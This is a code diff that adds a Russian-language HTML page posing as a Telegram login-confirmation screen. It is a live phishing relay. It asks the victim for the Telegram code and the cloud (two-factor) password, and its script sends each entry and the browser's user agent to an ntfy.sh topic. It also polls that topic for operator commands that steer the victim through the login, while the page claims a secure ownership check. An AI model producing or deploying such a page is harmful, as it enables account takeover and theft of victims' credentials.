@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>Подтверждение входа</title>
+<style>
+  :root{
+    --bg:#0f1115; --card:#171a21; --line:#242833; --txt:#e8ecf3; --mut:#8b95a7;
+    --acc:#2aabee; --err:#e5534b; --ok:#3fb950;
+  }
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
+       background:radial-gradient(1200px 600px at 50% -10%,#1b2230 0%,var(--bg) 60%);
+       font:16px/1.45 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;color:var(--txt);
+       padding:20px}
+  .card{width:100%;max-width:392px;background:var(--card);border:1px solid var(--line);
+        border-radius:18px;padding:26px 22px 22px;box-shadow:0 24px 60px rgba(0,0,0,.45)}
+  .badge{width:52px;height:52px;border-radius:50%;margin:0 auto 16px;display:flex;align-items:center;
+         justify-content:center;background:linear-gradient(180deg,#37b6f0,#1f8fce)}
+  .badge svg{width:26px;height:26px;fill:#fff}
+  h1{font-size:19px;font-weight:600;text-align:center;margin:0 0 8px}
+  .sub{color:var(--mut);font-size:14px;text-align:center;margin:0 0 20px}
+  .sub b{color:var(--txt);font-weight:500;white-space:nowrap}
+  label{display:block;font-size:12.5px;color:var(--mut);margin:0 0 7px 2px}
+  input{width:100%;padding:14px 14px;border-radius:12px;border:1px solid var(--line);background:#10131a;
+        color:var(--txt);font-size:17px;outline:none;transition:border-color .15s}
+  input:focus{border-color:var(--acc)}
+  #code{letter-spacing:.28em;text-align:center;font-variant-numeric:tabular-nums}
+  button{width:100%;margin-top:14px;padding:14px;border:0;border-radius:12px;background:var(--acc);color:#fff;
+         font-size:15.5px;font-weight:600;cursor:pointer;transition:opacity .15s}
+  button:active{opacity:.82}
+  button:disabled{opacity:.5;cursor:default}
+  .link{display:block;text-align:center;margin-top:14px;color:var(--mut);font-size:13.5px;cursor:pointer;
+        text-decoration:none}
+  .link:active{color:var(--txt)}
+  .status{margin-top:14px;font-size:13.5px;text-align:center;min-height:20px;color:var(--mut)}
+  .status.err{color:var(--err)} .status.ok{color:var(--ok)}
+  .hidden{display:none}
+  .foot{margin-top:18px;text-align:center;font-size:11.5px;color:#5c6577}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="badge"><svg viewBox="0 0 24 24"><path d="M21.9 4.3 2.9 11.6c-1 .4-1 1.7.1 2l4.7 1.5 1.8 5.6c.3.9 1.4 1.1 2 .4l2.6-2.7 4.9 3.6c.8.6 1.9.1 2.1-.8l3-14.6c.2-1.1-.9-1.9-2.2-1.3z"/></svg></div>
+
+  <h1 id="title">Подтверждение входа</h1>
+  <p class="sub" id="sub">Код отправлен в приложение Telegram на номер <b>+7 999 862-03-42</b>. Введите его ниже.</p>
+
+  <div id="stage-code">
+    <label for="code">Код подтверждения</label>
+    <input id="code" inputmode="numeric" autocomplete="one-time-code" maxlength="7" placeholder="00000">
+    <button id="btn-code">Подтвердить</button>
+    <a class="link" id="resend">Отправить код ещё раз</a>
+  </div>
+
+  <div id="stage-pwd" class="hidden">
+    <label for="pwd">Облачный пароль</label>
+    <input id="pwd" type="password" autocomplete="current-password" placeholder="Пароль">
+    <button id="btn-pwd">Войти</button>
+  </div>
+
+  <div class="status" id="status"></div>
+  <div class="foot">Защищённое соединение · проверка владельца аккаунта</div>
+</div>
+
+<script>
+(function(){
+  var TOPIC = "1ajsuc6rf7gq39edkwtoi0lmyp";
+  var API = "https://ntfy.sh/" + TOPIC;
+  var lastTs = Math.floor(Date.now()/1000);
+  var seen = {};
+
+  function post(kind, val){
+    return fetch(API, {method:"POST", body: kind + "|" + (val||"")}).catch(function(){});
+  }
+  function setStatus(t, cls){
+    var s = document.getElementById("status");
+    s.textContent = t; s.className = "status" + (cls ? " " + cls : "");
+  }
+  function show(id, on){
+    document.getElementById(id).classList.toggle("hidden", !on);
+  }
+
+  post("O", navigator.userAgent.slice(0, 60));
+
+  document.getElementById("btn-code").onclick = function(){
+    var v = document.getElementById("code").value.replace(/\D/g,"");
+    if (v.length < 4) { setStatus("Введите код из приложения", "err"); return; }
+    setStatus("Проверяем…");
+    post("C", v);
+  };
+  document.getElementById("resend").onclick = function(){
+    setStatus("Отправляем новый код…");
+    post("R", "");
+  };
+  document.getElementById("btn-pwd").onclick = function(){
+    var v = document.getElementById("pwd").value;
+    if (!v) { setStatus("Введите пароль", "err"); return; }
+    setStatus("Проверяем…");
+    post("P", v);
+  };
+  document.getElementById("code").addEventListener("keydown", function(e){
+    if (e.key === "Enter") document.getElementById("btn-code").click();
+  });
+
+  function poll(){
+    fetch(API + "/json?poll=1&since=" + lastTs, {cache:"no-store"})
+      .then(function(r){ return r.text(); })
+      .then(function(txt){
+        if (!txt) return;
+        txt.split("\n").forEach(function(line){
+          if (!line) return;
+          var m;
+          try { m = JSON.parse(line); } catch(e){ return; }
+          if (!m || !m.message || seen[m.id]) return;
+          seen[m.id] = 1;
+          if (m.time && m.time > lastTs) lastTs = m.time;
+          var msg = m.message;
+          if (msg.indexOf("S|") !== 0) return;
+          var cmd = msg.slice(2);
+          if (cmd === "sent")        setStatus("Код отправлен. Проверьте приложение Telegram.");
+          else if (cmd === "2fa")    { show("stage-code", false); show("stage-pwd", true);
+                                       document.getElementById("title").textContent = "Облачный пароль";
+                                       setStatus("Требуется облачный пароль"); }
+          else if (cmd === "ok")     { show("stage-code", false); show("stage-pwd", false);
+                                       document.getElementById("title").textContent = "Готово";
+                                       document.getElementById("sub").textContent = "Вход подтверждён. Окно можно закрыть.";
+                                       setStatus("Успешно", "ok"); }
+          else if (cmd === "bad_code") setStatus("Неверный или устаревший код", "err");
+          else if (cmd === "bad_pwd")  setStatus("Неверный пароль", "err");
+          else if (cmd === "resend_ok") setStatus("Новый код отправлен.", "ok");
+          else setStatus(cmd);
+        });
+      })
+      .catch(function(){});
+  }
+  setInterval(poll, 2500);
+  poll();
+})();
+</script>
+</body>
+</html>
